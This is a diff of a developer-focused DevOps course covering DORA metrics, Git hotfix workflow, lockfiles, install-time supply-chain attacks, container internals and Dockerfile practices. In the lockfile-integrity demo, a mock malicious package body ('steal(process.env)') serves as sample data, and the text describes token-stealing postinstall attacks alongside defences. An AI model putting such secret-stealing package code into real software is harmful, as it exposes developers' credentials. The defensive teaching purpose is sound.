@@ -8,7 +8,7 @@ Description: A developer-centric DevOps course from Basic to Advanced covering D
 
 # DevOps
 
-This course is written for the person who *writes the application*, not the person who administers the cluster. Start with **Basic** (Units 1–4) to master what you touch every week — reproducible builds, Dockerfiles, Compose, the six Kubernetes objects developers write, CI pipelines, and `kubectl` debugging — then continue into **Advanced** (Units 5–9) for Linux and container internals, production Kubernetes, Terraform, GitOps, zero-downtime database migrations, OpenTelemetry, SLOs, and supply-chain security. Every mechanism worth seeing is an interactive animation: press **Play**, then step through it with the arrows.
+This course is written for the person who *writes the application*, not the person who administers the cluster. Start with **Basic** (Units 1–4) to master what you touch every week — reproducible builds, Dockerfiles, Compose, the Kubernetes objects developers write, CI pipelines, and `kubectl` debugging — then continue into **Advanced** (Units 5–9) for Linux and container internals, production Kubernetes, Terraform, GitOps, zero-downtime database migrations, OpenTelemetry, SLOs, and supply-chain security. Every mechanism worth seeing is an interactive animation: press **Play**, then step through it with the arrows.
 
 > **Key idea**
 >
@@ -87,9 +87,10 @@ Why DevOps exists, how to measure delivery flow, and the two developer habits ev
 ## 1. The Delivery Loop & DORA Metrics
 
 - **Deploy frequency** `on demand` <!-- great -->
-- **Lead time** `< 1 hour` <!-- great -->
-- **Change failure rate** `< 15%` <!-- good -->
-- **Time to restore** `< 1 hour` <!-- great -->
+- **Change lead time** `hours, not weeks` <!-- great -->
+- **Recovery time** `< 1 hour` <!-- great -->
+- **Change fail rate** `low and stable` <!-- good -->
+- **Rework rate** `most deploys are planned` <!-- good -->
 
 DevOps began as an answer to a broken incentive structure, not a shopping list of tools. Traditionally, developers were rewarded for shipping features and operations engineers were rewarded for preventing outages. Because every change carries risk, the two teams fought over every release, producing six-week batches, manual checklists, and Friday deployment freezes. DevOps aligns both sides around one shared goal — *working software in front of users, continuously* — and treats delivery as a **closed loop** where production telemetry feeds directly into the next engineering decision.
 
@@ -101,7 +102,33 @@ DevOps began as an answer to a broken incentive structure, not a shopping list o
 
 > **Interactive animation:** `feedback-loop` — rendered by the page script in the HTML version.
 
-Those four numbers in the strip above are the **DORA metrics**, distilled from a decade of industry research. Two measure throughput (**Deployment Frequency** and **Lead Time for Changes**), and two measure stability (**Change Failure Rate** and **Failed Deployment Recovery Time**). The key insight is that throughput and stability move *together*: smaller batches have fewer interacting bugs, faster reviews, and trivial rollbacks.
+The five numbers in the strip above are the **DORA metrics** (DORA is the DevOps Research and Assessment programme). Older books list four; the current model has five, in two groups:
+
+1. **Throughput — how many changes get through.** *Change lead time* (commit to production), *deployment frequency*, and *failed deployment recovery time* (how long until a bad deploy is repaired; older texts call it MTTR or "time to restore").
+2. **Instability — how often a change goes wrong.** *Change fail rate* (share of deployments that need a rollback or hotfix) and *deployment rework rate* (share of deployments that were unplanned and only happened because of a production incident; added in 2024).
+
+The key insight is that speed and stability usually move *together*: smaller batches have fewer interacting bugs, faster reviews, and easy rollbacks. Two warnings about old slides: the famous "elite / high / medium / low" table is gone (the 2025 report describes seven team profiles instead), and the metrics compare one service with its own past, not team A with team B.
+
+**Code — the DORA metrics from a list of deploys**
+
+```javascript
+const deploys = [
+  { id: "d1", leadMins: 35, failed: false, planned: true },
+  { id: "d2", leadMins: 50, failed: true, planned: true, recoveryMins: 18 },
+  { id: "d3", leadMins: 12, failed: false, planned: false },   // the hotfix for d2
+  { id: "d4", leadMins: 40, failed: false, planned: true },
+  { id: "d5", leadMins: 30, failed: false, planned: true },
+];
+
+const median = (xs) => [...xs].sort((a, b) => a - b)[Math.floor(xs.length / 2)];
+const share = (f) => `${(deploys.filter(f).length / deploys.length) * 100}%`;
+
+console.log("Median lead time:", median(deploys.map((d) => d.leadMins)), "min");   // Median lead time: 35 min
+console.log("Change fail rate:", share((d) => d.failed));                          // Change fail rate: 20%
+console.log("Rework rate:", share((d) => !d.planned));                             // Rework rate: 20%
+console.log("Recovery time:", median(deploys.filter((d) => d.failed).map((d) => d.recoveryMins)), "min");
+// Recovery time: 18 min
+```
 
 ```python
 deploys = [
@@ -123,11 +150,11 @@ print(f"Time to restore: {mttr} min")            # Time to restore: 18 min
 ```
 
 - **Strength — outcomes, not vanity activity** You cannot improve lead time or recovery time by working harder or buying a dashboard; you have to fix a real bottleneck in testing, review, or rollout.
-- **Weakness — silent on product value** Elite DORA metrics prove your delivery machine is fast and safe, not that users want the feature you shipped. Pair them with product metrics.
+- **Weakness — silent on product value** Good DORA metrics show that your delivery machine is fast and safe, not that users want the feature you shipped. Pair them with product metrics.
 
 > **Warning**
 >
-> **Never optimise deploy frequency in isolation.** Splitting one risky release into five empty deploys games the number while pushing change failure rate up. Always read all four DORA metrics together.
+> **Never optimise deploy frequency in isolation.** Splitting one risky release into five empty deploys improves the number and nothing else. Always read the five DORA metrics together.
 
 **Interview question**
 
@@ -138,12 +165,12 @@ Refuse to simply run the same four-hour manual release every day — that multip
 **Answer — measure commit-to-deploy lead time**
 
 ```bash
-# Compare the last two production deploy tags to find commit age in hours
-git log --format='%h %ct' v1.4.0..v1.4.1
-# a3f91c2 1733660400
-# 7b20e4d 1733664000
+# Commit time of every change that went out with v1.4.1 (compare with the deploy time)
+git log --format='%h %cI' v1.4.0..v1.4.1
+# a3f91c2 2026-12-08T09:00:00+00:00
+# 7b20e4d 2026-12-08T08:15:00+00:00
 
-# Deploy frequency over the last 7 days from release tags
+# Deploy frequency: one tag per deploy, last five deploys
 git tag --list 'deploy-2026-*' | tail -5
 # deploy-2026-12-04
 # deploy-2026-12-05
@@ -159,6 +186,31 @@ authored = datetime(2026, 12, 8, 9, 0, tzinfo=timezone.utc)
 deployed = datetime(2026, 12, 8, 9, 42, tzinfo=timezone.utc)
 lead_minutes = int((deployed - authored).total_seconds() // 60)
 print(f"Commit lead time: {lead_minutes} minutes")   # Commit lead time: 42 minutes
+```
+
+**Interview question**
+
+*After your team adopted AI coding assistants, deployment frequency doubled and lead time halved. In the same quarter the rework rate went from 8% to 25%. Management wants to celebrate. What do you tell them, and what do you change?*
+
+1. **What the numbers say**: throughput went up and stability went down. One deploy in four now exists only to repair an earlier one, so a large part of the "doubled frequency" is repair work.
+2. **Why it happens**: writing code became faster, but review, tests and rollout did not. More code reaches the same gates, and the gates let more mistakes through.
+3. **What to change**: keep the changes small (assistants make very large pull requests easy), strengthen the automatic tests on the paths that failed, and put risky changes behind a canary (§32) or a flag (§34).
+4. **What to report**: planned deploys per week next to the rework rate. If planned deploys did not rise, delivery did not get faster.
+
+**Answer — separate planned work from repair work**
+
+```javascript
+const before = { deploysPerWeek: 20, reworkRate: 0.08 };
+const after = { deploysPerWeek: 40, reworkRate: 0.25 };
+
+const split = ({ deploysPerWeek, reworkRate }) => {
+  const rework = deploysPerWeek * reworkRate;
+  return { planned: Math.round(deploysPerWeek - rework), rework: Math.round(rework) };
+};
+
+console.log("before:", split(before));   // before: { planned: 18, rework: 2 }
+console.log("after:", split(after));     // after: { planned: 30, rework: 10 }
+// Real progress is 18 -> 30, not 20 -> 40, and repair work grew five times
 ```
 
 <a id="2-git-workflow"></a>
@@ -191,9 +243,9 @@ echo "Building app:${SHA}"
 
 # Promote the exact same image digest from staging to prod — no rebuild
 docker buildx imagetools create \
-  ghcr.io/acme/api@sha256:4b825dc642cb6eb9a060e54bf8d69288fbee4904 \
-  --tag ghcr.io/acme/api:prod-2026-12-08
-# ghcr.io/acme/api:prod-2026-12-08 -> sha256:4b825dc642cb6eb9a060e54bf8d69288fbee4904
+  --tag ghcr.io/acme/api:prod-2026-12-08 \
+  ghcr.io/acme/api@sha256:7d3e9f8c1b2a4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6
+# Only a new name for the same digest is pushed; no layer is built or uploaded again
 ```
 
 - **Strength — trivial bisect and rollback** When every PR is small and every build is immutable, reverting a bad deploy means pointing production at the previous digest and taking one clean `git revert`.
@@ -207,7 +259,7 @@ docker buildx imagetools create \
 
 *Your CI pipeline currently builds a fresh Docker image on the `staging` branch and another fresh image when code merges to `prod`. A bug appears only in production even though the Git diff is empty. How could that happen?*
 
-Two separate builds at different times are not the same artifact. Between the staging build and the production build, an unpinned base image (`python:3.12-slim`), an unlocked transitive dependency, or a system package (`apt-get upgrade`) changed upstream. The fix is to build once on `main`, record the immutable `sha256` digest, run tests against that digest, and deploy that exact digest to staging and production with only runtime environment variables changed.
+Two separate builds at different times are not the same artifact. Between the staging build and the production build, a base image referenced by tag only (`python:3.14-slim`), an unlocked transitive dependency, or a system package (`apt-get upgrade`) changed upstream. The fix is to build once on `main`, record the immutable `sha256` digest, run tests against that digest, and deploy that exact digest to staging and production with only runtime environment variables changed.
 
 **Answer — compare immutable promotion vs rebuild-per-env**
 
@@ -222,12 +274,33 @@ print("Same Git commit:", same_code)    # Same Git commit: True
 print("Same tested bytes:", same_bytes) # Same tested bytes: False
 ```
 
+**Interview question**
+
+*Production runs commit `A`. Since then 14 more commits landed on `main`, two of them behind flags that are still off. A critical bug is found in production. Trunk-based development has no long-lived release branch, so how do you ship the fix?*
+
+1. **Stop the damage first**: turn the flag off, or roll back to the previous digest if the bug came with the last deploy. Often this ends the emergency.
+2. **Default — fix forward**: write the fix on `main` with a test, let the pipeline run, and deploy `main` with all 14 commits. This is safe when `main` is really always releasable, which is what you pay the small PRs and the flags for.
+3. **Exception — a short release branch**: if one of the 14 commits must not go out yet, create a branch from commit `A`, `git cherry-pick` the fix *from `main`*, build one new image, deploy it, and delete the branch.
+4. **Fix on `main` first, always**. If the fix exists only on the release branch, the next normal deploy brings the bug back. That is the classic hotfix mistake.
+
+**Answer — the exception path as commands**
+
+```bash
+# The fix is already merged to main as commit f13d42a
+git switch -c hotfix/2026-12-08 9f4c2a1      # 9f4c2a1 = the commit that production runs
+git cherry-pick -x f13d42a                   # -x records the original commit id in the message
+git push origin hotfix/2026-12-08            # CI builds one image and records its digest
+
+# After the deploy: the branch has done its job
+git push origin --delete hotfix/2026-12-08
+```
+
 <a id="3-dependencies-lockfiles"></a>
 
 ## 3. Reproducible Builds, Lockfiles & Supply-Chain Basics
 
 - **Pinning** `commit lockfiles` <!-- great -->
-- **Install flag** `--frozen-lockfile` / `npm ci` <!-- great -->
+- **Install in CI** `npm ci` <!-- great -->
 - **Base images** `pin minor + digest` <!-- good -->
 
 "It works on my machine" is almost always a dependency drift problem. Manifest files (`package.json`, `pyproject.toml`, `requirements.txt`) express *ranges* like `^2.1.0` or `>=1.4`. When two developers or CI install from a range on different days, they get different transitive packages. A **lockfile** (`package-lock.json`, `uv.lock`, `poetry.lock`, `go.sum`) records the exact resolved version and cryptographic hash of every direct and transitive dependency so every machine installs the exact same dependency tree.
@@ -247,9 +320,28 @@ npm ci
 # added 142 packages, and audited 143 packages in 3s
 # found 0 vulnerabilities
 
-# Python (uv) equivalent: refuse to mutate lockfile in CI
-uv sync --frozen
+# Python (uv) equivalent: fail if uv.lock does not match pyproject.toml
+uv sync --locked
 # Audited 28 packages in 42ms
+# (--frozen also leaves the lockfile alone, but it does not check that it is up to date)
+```
+
+**Code — what the integrity field in a lockfile protects against**
+
+```javascript
+import { createHash } from "node:crypto";
+
+// The same format as the "integrity" field in package-lock.json
+const integrity = (bytes) => "sha512-" + createHash("sha512").update(bytes).digest("base64");
+
+const published = Buffer.from("module.exports = () => 'hello'");
+const lockfile = { "left-pad@1.3.0": integrity(published) };   // recorded when the PR was reviewed
+
+const download = (bytes) =>
+  integrity(bytes) === lockfile["left-pad@1.3.0"] ? "install" : "EINTEGRITY: refuse to install";
+
+console.log(download(published));                                              // install
+console.log(download(Buffer.from("module.exports = () => steal(process.env)")));   // EINTEGRITY: refuse to install
 ```
 
 ```python
@@ -271,6 +363,24 @@ print("Short hash:", actual_sha256[:12])                 # Short hash: 3168e8d8b
 >
 > **Never add `package-lock.json`, `uv.lock`, or `go.sum` to `.gitignore` for applications.** Libraries leave ranges flexible for consumers, but deployable applications *must* commit their lockfiles.
 
+### Install-time attacks and the cool-down rule
+
+A lockfile stops *silent* changes. It does not help when you update to a version that was malicious from the start. This happened several times on npm since September 2025: attackers took over maintainer accounts, published a new patch version of a popular package, and the package stole tokens from every machine that installed it. Most of these versions were found and removed within hours, which gives you four cheap defences:
+
+1. **Wait before you upgrade (cool-down)**. Do not install versions that are only a few days old. npm has `min-release-age` (in days), pnpm has `minimumReleaseAge` (in minutes), Dependabot and Renovate have similar settings.
+2. **Do not run install scripts by default**. A `postinstall` script runs with your user rights before you import anything. npm 12 blocks dependency scripts unless the project approves them; pnpm has done this since version 10.
+3. **Do not install where secrets are**. Run the install step in a CI job that has no deploy keys and no publish token.
+4. **Publish without a stored token**. If you publish packages, use trusted publishing (a short-lived identity from the CI run, §30) instead of a long-lived npm token that a worm can steal.
+
+```bash
+# .npmrc in the repository: ignore versions younger than 7 days
+npm config set min-release-age=7 --location=project
+
+# npm 12: show dependencies that want to run install scripts, then approve only the ones you need
+npm approve-scripts --allow-scripts-pending
+npm approve-scripts esbuild
+```
+
 **Interview question**
 
 *Why does `npm ci` delete `node_modules` and fail if `package.json` doesn't match `package-lock.json`, whereas `npm install` silently updates the lockfile?*
@@ -287,6 +397,32 @@ missing = [pkg for pkg in manifest if pkg not in lockfile]
 print("Unlocked packages:", missing)   # Unlocked packages: []
 ```
 
+**Interview question**
+
+*CI runs `npm ci`. On Tuesday Renovate opens a PR that updates a logging library from `4.1.2` to `4.1.3`; the tests are green and it is merged. On Wednesday it becomes known that `4.1.3` steals environment variables in a `postinstall` script. Which of these would have helped: the lockfile, `npm ci`, the integrity hash, a cool-down, blocked install scripts?*
+
+1. **Lockfile, `npm ci`, integrity hash — no.** They guarantee that you install exactly what the PR recorded. The PR recorded the malicious version, so all three worked as designed.
+2. **Cool-down of a few days — yes.** Renovate would not have proposed a version that was one day old, and the registry had removed it before the waiting time was over.
+3. **Blocked install scripts — yes for this attack.** The payload never runs during the install. It would still run if the malicious code sat in the library itself and your app imported it.
+4. **What to do now**: treat every machine that installed `4.1.3` as compromised, including the CI runner that tested the PR *before* the merge. Rotate every secret that was in its environment, then pin `4.1.2` and rebuild.
+
+**Answer — a cool-down check, the rule in ten lines**
+
+```javascript
+const DAY = 24 * 60 * 60 * 1000;
+const now = Date.parse("2026-12-08T10:00:00Z");
+const releases = [
+  { version: "4.1.3", published: "2026-12-07T21:00:00Z" },
+  { version: "4.1.2", published: "2026-10-02T08:00:00Z" },
+];
+
+const allowed = (minDays) =>
+  releases.find((r) => now - Date.parse(r.published) >= minDays * DAY)?.version;
+
+console.log("no cool-down:", allowed(0));   // no cool-down: 4.1.3
+console.log("7 days:", allowed(7));         // 7 days: 4.1.2
+```
+
 <a id="unit-2"></a>
 
 ## Unit 2 — Docker for Developers
@@ -297,7 +433,7 @@ What a container actually is under the hood, how to write fast, slim Dockerfiles
 
 ## 4. What a Container Actually Is
 
-- **Start time** `~50 ms` <!-- great -->
+- **Start time** `under a second` <!-- great -->
 - **Kernel** `shared with host` <!-- ok -->
 - **Sees** `namespaces` <!-- good -->
 - **Uses** `cgroups` <!-- good -->
@@ -305,6 +441,8 @@ What a container actually is under the hood, how to write fast, slim Dockerfiles
 A container is not a lightweight virtual machine, and the distinction matters the very first time something breaks. A VM boots its own operating system kernel on virtualised hardware. A container is an **ordinary Linux process** running on the host kernel, wrapped in two kernel features: **namespaces** restrict what the process can *see* (its own process tree, filesystem root, hostname, and network stack), and **cgroups** cap what it can *consume* (CPU, memory, PIDs).
 
 Because no kernel boots, containers start in milliseconds and carry only megabytes of overhead. On macOS or Windows, Docker Desktop runs a tiny hidden Linux VM so Linux containers have a Linux kernel to share.
+
+> **Diagram:** `vm-vs-container` — A VM brings its own kernel, a container borrows the host's. Left: hardware → hypervisor → two guest kernels → apps. Right: hardware → one host kernel → namespaces + cgroups → processes.
 
 > **Analogy** 🏨
 >
@@ -316,7 +454,7 @@ Because no kernel boots, containers start in milliseconds and carry only megabyt
 
 ```bash
 # Start nginx in the background
-docker run -d --name web nginx:1.27-alpine
+docker run -d --name web nginx:1.30-alpine
 # 9a7f3c1e8b024f6a1c8d9e0b...
 
 # Inside the container, nginx thinks it is PID 1
@@ -331,7 +469,7 @@ docker run --rm --memory=256m alpine cat /sys/fs/cgroup/memory.max
 ```
 
 - **Strength — ends environment drift** Your runtime, OS libraries, and app code ship as one immutable filesystem, so local dev, CI, and production execute identical bytes.
-- **Weakness — process isolation is not VM security** Root inside a container maps to root on the host if a kernel bug or bad volume mount is exploited. Always run as a non-root user.
+- **Weakness — process isolation is not VM security** By default UID 0 inside a container is UID 0 on the host, so a kernel bug or a careless volume mount can give an attacker root on the machine. Run as a non-root user, and see user namespaces in §18.
 
 > **Warning**
 >
@@ -341,7 +479,7 @@ docker run --rm --memory=256m alpine cat /sys/fs/cgroup/memory.max
 
 *A teammate asks: "Why use Docker when we already have VMs — aren't VMs more secure?" How do you answer?*
 
-VMs *do* provide a stronger isolation boundary (a hypervisor plus separate kernels), which is why untrusted multi-tenant workloads use microVMs like Firecracker or gVisor. As an application developer, though, you adopt containers for **packaging and speed**: a 60 MB artifact described by a code-reviewed `Dockerfile` that boots in 50 ms so CI can spin up your service plus Postgres in seconds. In production, most teams get the best of both worlds by running containers *inside* cloud VMs.
+VMs *do* provide a stronger isolation boundary (a hypervisor plus separate kernels), which is why platforms that run untrusted code add a second wall: microVMs like Firecracker (a small VM per container) or gVisor (a user-space kernel that handles the system calls). As an application developer, though, you adopt containers for **packaging and speed**: a small artifact described by a code-reviewed `Dockerfile` that starts in under a second, so CI can bring up your service plus Postgres in seconds. In production, most teams get the best of both worlds by running containers *inside* cloud VMs.
 
 **Answer — inspect container vs host identity in Python**
 
@@ -357,6 +495,37 @@ info = {
 print(info)   # {'kernel_shared': True, 'pid_inside_container': 1, 'memory_limit_mib': 256}
 ```
 
+**Interview question**
+
+*You start a container with `--cpus=1` on a 64-core server. Inside it, your Node.js app creates one worker per CPU with `os.cpus().length` and becomes very slow. What happened?*
+
+1. **`--cpus=1` is a cgroup limit, not a namespace.** It limits how much CPU *time* the container gets. It does not hide the other cores: `/proc/cpuinfo` still shows all of them.
+2. **So the app sees 64 cores and starts 64 workers**, which then share one core of CPU time. You pay for the memory of 64 processes and for constant switching between them, and the kernel stops the whole group whenever the quota is used up (§18).
+3. **The fix is to set the number yourself**: pass the worker count as configuration, next to the CPU limit in the same file. Some runtimes read the cgroup limit (the JVM, Go since 1.25), others do not, so do not guess.
+
+The measurement below was made on a 4-core machine with a limit of one CPU:
+
+**Answer — what the runtime reports under a CPU limit**
+
+```bash
+docker run --rm --cpus=1 node:26-alpine node -p 'require("os").cpus().length'
+# 4
+docker run --rm --cpus=1 python:3.14-slim python -c 'import os; print(os.cpu_count())'
+# 4
+```
+
+```javascript
+// Read the worker count from the environment; never derive it from the number of cores
+const workers = (env) => {
+  const n = Number(env.WEB_CONCURRENCY ?? 1);
+  if (!Number.isInteger(n) || n < 1) throw new Error("WEB_CONCURRENCY must be a positive integer");
+  return n;
+};
+
+console.log(workers({ WEB_CONCURRENCY: "2" }));   // 2
+console.log(workers({}));                         // 1
+```
+
 <a id="5-images-dockerfile"></a>
 
 ## 5. Images, Layers & Writing a Clean Dockerfile
@@ -365,7 +534,7 @@ print(info)   # {'kernel_shared': True, 'pid_inside_container': 1, 'memory_limit
 - **Container** `image + thin writable layer` <!-- good -->
 - **Cache rule** `order stable → volatile` <!-- great -->
 
-An **image** is a stack of read-only filesystem layers, where each instruction in your `Dockerfile` (`FROM`, `COPY`, `RUN`) creates a new layer on top of the previous one. When you run a container, Docker mounts one thin **writable layer** on top. Deleting the container deletes that writable layer; the underlying image is untouched.
+An **image** is a stack of read-only filesystem layers. Each `COPY`, `ADD` or `RUN` instruction in your `Dockerfile` puts a new layer on top of the previous one; `ENV`, `CMD` or `USER` only change metadata. When you run a container, Docker mounts one thin **writable layer** on top. Deleting the container deletes that writable layer; the underlying image is untouched.
 
 Understanding layer caching is the difference between a 4-second rebuild and a 4-minute rebuild. Docker caches each layer by its instruction and input file checksums. The moment one layer changes, **every layer after it is invalidated and rebuilt from scratch**. Therefore, always copy your dependency manifest (`package.json`, `requirements.txt`) and install packages *before* copying your application source code.
 
@@ -377,37 +546,41 @@ Understanding layer caching is the difference between a 4-second rebuild and a 4
 
 > **Interactive animation:** `image-layers` — rendered by the page script in the HTML version.
 
-```bash
+> **Diagram:** `layer-order` — One changed line of source: the wrong order repeats the install, the right order does not. Left: `COPY . .` → `npm ci` runs again. Right: `COPY package*.json` → `npm ci` cached → only `COPY src/` runs.
+
+```dockerfile
 # Dockerfile — ordered from least-frequently changed to most-frequently changed
-FROM python:3.12-slim
+FROM python:3.14-slim
 
 WORKDIR /app
 
-# 1. Copy only dependency metadata first so this layer stays cached
+# 1. Things that almost never change: the non-root user
+RUN useradd --create-home --uid 10001 appuser
+
+# 2. Copy only dependency metadata so the install layer stays cached
 COPY requirements.txt .
 RUN pip install --no-cache-dir -r requirements.txt
 
-# 2. Copy app source last (changes on every edit)
+# 3. Copy app source last (changes on every edit)
 COPY src/ ./src/
 
-# 3. Drop root privileges
-RUN useradd --create-home appuser
-USER appuser
+# 4. Drop root privileges (metadata only; a number is easier to verify than a name, see §21)
+USER 10001
 
 EXPOSE 8000
 CMD ["python", "-m", "uvicorn", "src.main:app", "--host", "0.0.0.0", "--port", "8000"]
 ```
 
 ```bash
-# Build with a `.dockerignore` excluding .git, __pycache__, .venv, .env
+# Second build after editing one file in src/ (with a .dockerignore, see below)
 docker build -t acme/api:dev .
-# [1/6] FROM python:3.12-slim
-# [2/6] WORKDIR /app
-# [3/6] COPY requirements.txt .           CACHED
-# [4/6] RUN pip install ...               CACHED
-# [5/6] COPY src/ ./src/                  0.1s
-# [6/6] RUN useradd ...                   CACHED
-# => exporting to image                   done (0.4s)
+# [1/6] FROM python:3.14-slim
+# [2/6] WORKDIR /app                      CACHED
+# [3/6] RUN useradd ...                   CACHED
+# [4/6] COPY requirements.txt .           CACHED
+# [5/6] RUN pip install ...               CACHED
+# [6/6] COPY src/ ./src/                  0.1s
+# => exporting to image                   done
 ```
 
 - **Strength — blazing-fast incremental builds** Properly ordered layers plus a `.dockerignore` make rebuilds near-instant both locally and in CI.
@@ -416,6 +589,31 @@ docker build -t acme/api:dev .
 > **Warning**
 >
 > **Deleting a file in a later `RUN` instruction does NOT shrink the image.** Layers are immutable: if layer 3 downloads a 200 MB archive and layer 4 runs `rm archive.tar.gz`, layer 3 still ships all 200 MB. Download, unpack, and clean up in the *same* `RUN` command (or use a multi-stage build).
+
+### `.dockerignore` and cache mounts
+
+Two small additions keep builds fast and clean as the project grows:
+
+1. **`.dockerignore`** lists files that never leave your machine. Without it, `COPY . .` sends `.git/`, local dependencies and `.env` files to the builder. Every file that is sent can also change the cache key.
+2. **Cache mounts** (`RUN --mount=type=cache`) keep the package manager's download folder between builds, outside the image. When the lockfile changes, the install layer runs again, but unchanged packages come from the cache instead of the network. The folder never becomes part of a layer, so the image does not grow.
+
+```text
+# .dockerignore
+.git
+node_modules
+.venv
+__pycache__
+.env*
+!.env.example
+Dockerfile
+*.md
+```
+
+```dockerfile
+# Dockerfile lines with cache mounts (BuildKit, the default builder)
+RUN --mount=type=cache,target=/root/.npm npm ci
+RUN --mount=type=cache,target=/root/.cache/pip pip install -r requirements.txt
+```
 
 **Interview question**
 
@@ -443,17 +641,39 @@ for prev, curr in zip(prev_layers, curr_layers):
 # COPY src   -> REBUILT
 ```
 
+**Interview question**
+
+*A Dockerfile has `RUN apt-get update` on one line and `RUN apt-get install -y curl` on the next. It worked for months. Today you add `git` to the second line and the build fails with `404 Not Found` for a package file. Nothing else changed. Explain it with the layer cache.*
+
+1. **Line 1 did not run today.** Its text is the same as months ago and nothing before it changed, so the builder reused the cached layer, with a package index that is months old.
+2. **Line 2 did run**, because its text changed. It asked for the exact versions named in the old index, and the mirror deleted those files long ago: 404.
+3. **Fix**: put both in one `RUN`, so they are always cached or executed together, and delete the index in the same layer so it does not add size.
+4. **The general rule**: the cache key of a `RUN` line is its *text* plus the layers below it, not what the network would return. For the same reason a cached `RUN curl https://…/latest.tar.gz` never gets the new file.
+
+**Answer — one layer, no stale index, no extra size**
+
+```bash
+# Dockerfile
+RUN apt-get update \
+ && apt-get install -y --no-install-recommends curl git \
+ && rm -rf /var/lib/apt/lists/*
+
+# To refresh OS packages on purpose (for example in a weekly rebuild job):
+docker build --pull --no-cache -t acme/api:weekly .
+```
+
 <a id="6-multi-stage-builds"></a>
 
 ## 6. Multi-Stage Builds, Build Secrets & Slim Images
 
 - **Pattern** `builder → runtime stage` <!-- great -->
-- **Size drop** `~900 MB → ~40 MB` <!-- great -->
+- **Size (Node)** `1.85 GB → 258 MB` <!-- great -->
+- **Size (Go)** `1.36 GB → 15 MB` <!-- great -->
 - **Secrets** `--mount=type=secret` <!-- great -->
 
 Your application needs compilers (`gcc`, `rustc`, `tsc`), build tools, and dev dependencies to *build*, but none of them to *run*. Shipping build tools in production bloats pull times, wastes memory, and hands an attacker `curl`, `bash`, and a C compiler if your app is ever compromised. A **multi-stage Dockerfile** uses one `FROM ... AS builder` stage to compile and install, then starts a clean runtime `FROM` stage and copies *only* the compiled output across.
 
-When installing from a private registry during `docker build`, never pass tokens via `ARG` or `ENV` — those values are baked permanently into image metadata (`docker history`). Use BuildKit **secret mounts** (`--mount=type=secret`), which expose the secret only during that single `RUN` step and leave zero trace in the final image.
+When installing from a private registry during `docker build`, never pass tokens via `ARG` or `ENV`. An `ENV` value is stored in the image configuration, and an `ARG` value shows up in the build history (`docker history`) and in the build provenance that CI attaches to the image. Use BuildKit **secret mounts** (`--mount=type=secret`), which expose the secret only during that single `RUN` step and leave zero trace in the final image.
 
 > **Analogy** 🏗️
 >
@@ -463,9 +683,9 @@ When installing from a private registry during `docker build`, never pass tokens
 
 > **Interactive animation:** `multi-stage` — rendered by the page script in the HTML version.
 
-```bash
+```dockerfile
 # Multi-stage Dockerfile for a TypeScript/Node service
-FROM node:22-alpine AS builder
+FROM node:26-alpine AS builder
 WORKDIR /app
 COPY package.json package-lock.json ./
 # Mount a private npm token safely without baking it into any layer
@@ -475,9 +695,10 @@ COPY src/ ./src/
 RUN npm run build && npm prune --omit=dev
 
 # Final runtime image: no TypeScript compiler, no devDependencies, no .npmrc
-FROM node:22-alpine AS runtime
+FROM node:26-alpine AS runtime
 WORKDIR /app
 ENV NODE_ENV=production
+COPY --from=builder /app/package.json ./
 COPY --from=builder /app/node_modules ./node_modules
 COPY --from=builder /app/dist ./dist
 USER node
@@ -488,13 +709,13 @@ CMD ["node", "dist/server.js"]
 ```bash
 # Build with BuildKit secret mount
 docker build --secret id=npmrc,src=$HOME/.npmrc -t acme/web:1.0 .
-# => [runtime 3/4] COPY --from=builder /app/dist ./dist   0.1s
+# => [runtime 5/5] COPY --from=builder /app/dist ./dist   0.1s
 # => exporting to image                                   done
 
-# Compare single-stage vs multi-stage size
+# The same small Express app: FROM node:26 in one stage, and the file above
 docker images --format "{{.Repository}}:{{.Tag}} {{.Size}}" acme/web
-# acme/web:single-stage 482MB
-# acme/web:1.0          138MB
+# acme/web:single-stage 1.85GB
+# acme/web:1.0 258MB
 ```
 
 - **Strength — smaller, faster, safer images** Fewer OS packages mean faster pod startup, lower registry bills, and dramatically fewer CVEs in security scans.
@@ -502,38 +723,81 @@ docker images --format "{{.Repository}}:{{.Tag}} {{.Size}}" acme/web
 
 > **Warning**
 >
-> **`ARG NPM_TOKEN` is NOT secret.** Anyone who can pull your image can run `docker history --no-trunc <image>` and read every `ARG` and `ENV` value ever set during the build. Always use `--mount=type=secret`.
+> **`ARG NPM_TOKEN` is NOT secret.** `docker history --no-trunc <image>` prints it in clear text next to every `RUN` line that came after it: `RUN |1 NPM_TOKEN=… /bin/sh -c npm ci`. Always use `--mount=type=secret`.
+
+### Choosing the runtime base image
+
+The last `FROM` line decides how much foreign software you ship and must keep patched. From largest to smallest, with sizes measured on disk:
+
+1. **Full image** (`node:26`, 1.8 GB): Debian with compilers and hundreds of packages. Use it only as a build stage.
+2. **Slim image** (`node:26-slim`, 360 MB; `python:3.14-slim`, 180 MB): Debian without the build tools. The safe default when a dependency ships prebuilt native code.
+3. **Alpine image** (`node:26-alpine`, 253 MB): small, but built on `musl` instead of `glibc`. A binary compiled for glibc fails with the confusing message `no such file or directory`, because the *loader* that the file asks for is missing.
+4. **Distroless or hardened image** (`gcr.io/distroless/nodejs26-debian13`, 248 MB; `gcr.io/distroless/static-debian13`, 7 MB): the runtime and nothing else, no shell and no package manager. The gain is not size but fewer packages, so fewer security findings. Docker also offers its Hardened Images free of charge since December 2025.
+
+Whichever you choose, pin it: `node:26-alpine` moves to a new build every few weeks. `FROM node:26-alpine@sha256:…` does not, and Renovate or Dependabot can propose the new digest as a reviewed PR.
 
 **Interview question**
 
-*Why does a Go or Rust service often shrink from 1.1 GB to under 20 MB with a multi-stage build, while Python and Node shrink less dramatically?*
+*Why does a Go or Rust service shrink from more than 1 GB to under 20 MB with a multi-stage build, while a Node or Python image stays above 150 MB?*
 
-Go and Rust compile to self-contained static binaries, so the final stage can use `scratch` or `gcr.io/distroless/static` (0–2 MB) with no runtime interpreter at all. Python and Node still need their interpreter (`python:3.12-slim` or `node:22-alpine`) plus runtime libraries, though multi-stage builds still strip out `gcc`, `build-essential`, `pip` caches, TypeScript compilers, and dev dependencies — typically cutting 60–80% of the image size.
+Go and Rust compile to one self-contained binary, so the final stage can use `scratch` (empty) or `gcr.io/distroless/static` (a few MB) with no interpreter at all. Python and Node still need their runtime (`python:3.14-slim`, `node:26-alpine`) plus its libraries, and that base alone is 180–250 MB on disk. The multi-stage build still removes the compilers, header files, package manager caches and dev dependencies, which is most of the original size.
+
